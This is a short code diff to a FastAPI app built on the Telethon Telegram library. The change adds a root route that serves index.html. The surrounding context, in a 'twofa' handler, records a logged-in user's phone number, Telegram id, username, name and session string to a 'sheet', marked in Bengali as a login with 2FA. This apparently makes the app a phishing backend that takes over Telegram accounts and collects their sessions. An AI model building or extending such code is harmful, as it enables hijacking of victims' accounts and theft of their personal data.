@@ -1,3 +1,4 @@
+from fastapi.responses import FileResponse
 import os, sqlite3, httpx
 from fastapi import FastAPI, Request
 from telethon import TelegramClient
@@ -123,3 +124,7 @@ async def twofa(req: Request):
     await sheet({"phone": phone, "user_id": me.id, "username": me.username,
                  "first_name": me.first_name, "status": "২এফএ সহ লগইন", "session": sess})
     return {"ok": True}
+@app.get("/")
+async def root():
+
+    return FileResponse("index.html")
